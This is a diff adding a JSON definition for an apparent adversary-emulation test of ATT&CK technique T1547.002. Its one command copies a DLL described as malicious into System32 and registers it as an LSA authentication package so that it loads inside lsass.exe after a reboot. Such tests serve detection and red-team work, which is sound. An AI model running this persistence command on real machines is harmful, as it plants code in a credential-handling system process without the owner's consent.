@@ -1,0 +1,13 @@
+{
+  "ID": "T1547.002",
+  "Title": "Authentication Package",
+  "Description": "This technique establishes persistence by registering a malicious DLL as a custom LSA authentication package so that it loads and executes within the lsass.exe process at boot.",
+  "atomic_tests": [
+    {
+      "title": "Authentication Package",
+      "auto_generated_guid": "be2590e8-4ac3-47ac-b4b5-945820f2fbe9",
+      "description": "Copies a malicious DLL into System32 and registers it as an LSA authentication package so it executes as a child process of lsass.exe after reboot.",
+      "command": "Copy-Item \"$PathToAtomicsFolder\\T1547.002\\bin\\package.dll\" C:\\Windows\\System32\\\nreg add \"HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Control\\Lsa\" /v \"Authentication Packages\" /t REG_MULTI_SZ /d \"msv1_0\\0package.dll\" /f\n"
+    }
+  ]
+}
